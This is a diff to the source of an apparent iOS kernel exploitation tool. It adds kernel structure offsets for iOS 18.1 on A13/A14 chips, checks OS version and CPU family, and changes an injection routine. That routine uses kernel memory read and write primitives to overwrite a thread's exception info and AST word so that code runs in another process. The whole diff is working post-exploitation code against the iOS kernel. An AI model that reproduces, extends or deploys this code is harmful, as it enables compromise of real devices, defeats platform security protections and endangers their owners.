@@ -24,10 +24,12 @@
 // (kernel MTE: reading past an element panics).
 #import <Foundation/Foundation.h>
 #include <mach/mach.h>
+#include <mach/machine.h>
 #include <pthread.h>
 #include <dlfcn.h>
 #include <sys/mman.h>
 #include <sys/stat.h>
+#include <sys/sysctl.h>
 #include <fcntl.h>
 #include <signal.h>
 #include <objc/runtime.h>
@@ -51,14 +53,14 @@ typedef struct {
     uint32_t i_th_options;          // thread: options (TH_IN_MACH_EXCEPTION = 0x8000)
     uint32_t i_th_kstack;           // thread: kernel_stack
     uint32_t i_th_jop;              // thread: machine.jop_pid (rop_pid 8 bytes before)
-    uint32_t i_th_excinfo;          // thread: mach_exc_info {os_reason, type, code, subcode}
+    uint32_t i_th_excinfo;          // thread: guard_exc_info code on iOS 18.1; mach_exc_info on iOS 27
     uint32_t i_th_tro;              // thread: t_tro (task_threads link 0x10 before)
     uint32_t i_th_mutex;            // thread: mutex (ast 4 bytes before, active bits 5 bytes before)
     uint32_t i_th_ctid;             // thread: ctid
     uint32_t i_tro_actions;         // thread_ro: exception actions (32 bytes each: port, flavor, behavior, ..)
     uint32_t i_proc_name;           // proc: p_name
 } inj_offsets_t;
-static inj_offsets_t g_off; static const inj_offsets_t *const O = &g_off; static int g_kerr, g_writes; static double g_t0;
+static inj_offsets_t g_off; static const inj_offsets_t *const O = &g_off; static int g_kerr, g_writes; static double g_t0; static BOOL g_lara_ios18_1;
 #define STEP(fmt, ...) L(@"[INJ] %4.1f s, %2d writes: " fmt, CFAbsoluteTimeGetCurrent() - g_t0, g_writes, ##__VA_ARGS__)
 #define CHECK(c, fmt, ...) do { if (!(c)) { L(@"[INJ] FAILED: " fmt, ##__VA_ARGS__); return -1; } } while (0)
 
@@ -364,22 +366,48 @@ static void *bootstrap_thread(void *p) { *(int *)p = bootstrap_main(); return NU
 int inject_bootstrap(void) { int r = -1; pthread_t t; if (pthread_create(&t, NULL, bootstrap_thread, &r)) return -1; pthread_join(t, NULL); return r; }
 
 // ---------------- injection offsets, found on the device ----------------
-// Nine fields have had the same value on every 27.0 kernel looked at (7 kernels, A13 ... M5) and are checked by the
-// reads of the bootstrap before anything is written (see INJECT_OFFSETS.md): they are defaults here. The fields of
-// struct thread behind machine.jop_pid move from chip to chip (0x408 ... 0x428 for t_tro), together:
-//     mutex = t_tro + 0x20, mach_exc_info = t_tro - 0x60, ctid = t_tro + 0xd8 (0xd0 on A13; 0xb0 on iOS 18.1 A14).
+// Defaults are the verified iOS 27 layout. The iOS 18.1 A13/A14 profile follows UserQamar/lara's offsets.m.
+// On iOS 27 the fields behind machine.jop_pid move from chip to chip (0x408 ... 0x428 for t_tro), together:
+//     mutex = t_tro + 0x20, mach_exc_info = t_tro - 0x60, ctid = t_tro + 0xd8 (0xd0 on A13).
 // So: read this app's newest kernel thread (0x600 bytes; the thread zone element is >= 0x780 everywhere), find one of
 // this app's own thread ids in it, and check the four neighbours that can be checked:
 //     list link before t_tro ends at the task's queue head, *t_tro points back to the thread, the state byte before
-//     the mutex is 0x07, mach_exc_info is zero, {0, rop_pid, jop_pid} at jop_pid equals the task's pair.
+//     the mutex is 0x07, exception info is zero, {0, rop_pid, jop_pid} at jop_pid equals the task's pair.
 static int inj_discover(void) {
+    g_lara_ios18_1 = NO;
     inj_offsets_t d = g_off;
     d.i_task_threads = 0x50; d.i_task_space = 0x310; d.i_space_table = 0x48; d.i_port_receiver = 0x48; d.i_th_options = 0xC8; d.i_th_kstack = 0xF0; d.i_th_jop = 0x1D8; d.i_tro_actions = 0x30; d.i_proc_name = 0x56D;
-    enum { TW = 0x600, KW = 0x680 }; static uint8_t tb[TW], kb[KW]; uint64_t q[3], tids[64]; int ntid = 0;
-    uint32_t taskBytes = KW;
     NSOperatingSystemVersion version = NSProcessInfo.processInfo.operatingSystemVersion;
     BOOL ios18_1 = version.majorVersion == 18 && version.minorVersion == 1;
+    if (!ios18_1 && version.majorVersion != 27) {
+        L(@"[INJ] no verified injection offsets for iOS %ld.%ld.%ld",
+          (long)version.majorVersion, (long)version.minorVersion,
+          (long)version.patchVersion);
+        return -1;
+    }
     if (ios18_1) {
+        uint32_t cpuFamily = 0;
+        size_t cpuFamilySize = sizeof(cpuFamily);
+        if (sysctlbyname("hw.cpufamily", &cpuFamily, &cpuFamilySize, NULL, 0) != 0 ||
+            cpuFamilySize != sizeof(cpuFamily)) {
+            L(@"[INJ] cannot identify CPU family for the iOS 18.1 layout");
+            return -1;
+        }
+        if (cpuFamily != CPUFAMILY_ARM_LIGHTNING_THUNDER &&
+            cpuFamily != CPUFAMILY_ARM_FIRESTORM_ICESTORM) {
+            L(@"[INJ] no Lara-backed iOS 18.1 injection layout for CPU family 0x%x", cpuFamily);
+            return -1;
+        }
+        g_lara_ios18_1 = YES;
+        d.i_task_space = 0x318; d.i_space_table = 0x20; d.i_port_receiver = 0x40;
+        d.i_th_options = 0x70; d.i_th_kstack = 0xF0; d.i_th_jop = 0x160;
+        // Three thread_ro port slots and the CSR self-port precede tro_exc_actions.
+        d.i_tro_actions = 0x50; d.i_proc_name = 0x57D;
+        L(@"[INJ] using Lara's iOS 18.1 A13/A14 offsets");
+    }
+    enum { TW = 0x600, KW = 0x680 }; static uint8_t tb[TW], kb[KW]; uint64_t q[3], tids[64]; int ntid = 0;
+    uint32_t taskBytes = KW;
+    if (g_lara_ios18_1) {
         // proc_task is 0xd88 bytes on this kernel; the task starts at proc+0x740.
         // Keep the final read at task+0x640 to its eight-byte remainder.
         taskBytes = 0x648;
@@ -415,12 +443,15 @@ static int inj_discover(void) {
     CHECK(ntro == 1, "offsets: t_tro found %d times below ctid (0x%x)", ntro, ctid);
     uint32_t ctidDistance = ctid - tro;
     CHECK(ctidDistance == 0xd8 || ctidDistance == 0xd0 ||
-          (ios18_1 && ctidDistance == 0xb0),
+          (g_lara_ios18_1 && ctidDistance == 0xb0),
           "offsets: ctid (0x%x) and t_tro (0x%x) are 0x%x apart, a distance not seen before", ctid, tro, ctidDistance);
-    uint32_t mtx = tro + 0x20, exc = tro - 0x60; uint64_t lk[2], trop, e3[3]; memcpy(lk, tb + tro - 0x10, 16); memcpy(&trop, tb + tro, 8); memcpy(e3, tb + exc, 24);
+    CHECK(!g_lara_ios18_1 || (tro == 0x380 && ctid == 0x430),
+          "Lara iOS 18.1 thread offsets changed (t_tro 0x%x ctid 0x%x)", tro, ctid);
+    // Lara's A14 mutex data is at 0x3b0 and AST at 0x3a4, placing M at 0x3a8.
+    uint32_t mtx = tro + (g_lara_ios18_1 ? 0x28 : 0x20), exc = tro - 0x60; uint64_t lk[2], trop, e3[3]; memcpy(lk, tb + tro - 0x10, 16); memcpy(&trop, tb + tro, 8); memcpy(e3, tb + exc, 24);
     CHECK(((lk[1] ^ head) << 8) == 0, "offsets: list link before t_tro (0x%x) is 0x%llx / 0x%llx, queue head 0x%llx", tro, lk[0], lk[1], head);
     CHECK((*(uint32_t *)(tb + mtx - 8) >> 24) == 0x07, "offsets: state word before the mutex (0x%x) is 0x%08x", mtx, *(uint32_t *)(tb + mtx - 8));
-    CHECK(!e3[0] && !e3[1] && !e3[2], "offsets: mach_exc_info (0x%x) is not zero", exc);
+    CHECK(!e3[0] && !e3[1] && !e3[2], "offsets: exception info (0x%x) is not zero", exc);
     CHECK(kp_ok(trop) && !kr(trop, q, 0x18) && ((q[0] ^ th) & 0xffffffffffull) == 0, "offsets: t_tro (0x%x) does not point back to the thread", tro);
     // jop_pid: {0, rop_pid, jop_pid} in the thread, the same pair side by side in the task
     int jop = -1, nj = 0;
@@ -643,7 +674,9 @@ static int bootstrap_main(void) {
     { uint64_t M = X + O->i_th_mutex, E = X + O->i_th_excinfo, lo = E - 0x20; static const uint8_t z[24];
       if (kr(lo, w, WIN)) return -1; const uint8_t *m = w + (M - lo);
       CHECK(!memcmp(w + 0x20, z, 24) && !(*(uint32_t *)(m - 4) & ~apc) && !*(uint32_t *)(m + 4), "thread changed meanwhile");
-      if (kw("exception info", E, 23) || kw("exception code", E + 8, 0xE000000000dbba00ull)) return -1;
+      if (g_lara_ios18_1) {
+          if (kw("guard exception code", E, 0xE000000000dbba00ull)) return -1;
+      } else if (kw("exception info", E, 23) || kw("exception code", E + 8, 0xE000000000dbba00ull)) return -1;
       uint64_t a8[2]; if (kr(M - 8, a8, 16)) return -1;
       CHECK(!((a8[0] >> 32) & ~(uint64_t)apc) && !(a8[1] >> 32), "AST word / mutex changed (0x%llx 0x%llx)", a8[0], a8[1]);
       g_writes++; if (fc_kwrite64("AST", M - 8, a8[0] | (0x1000ull << 32), 1)) return -1; }      // the thread may consume the AST at once
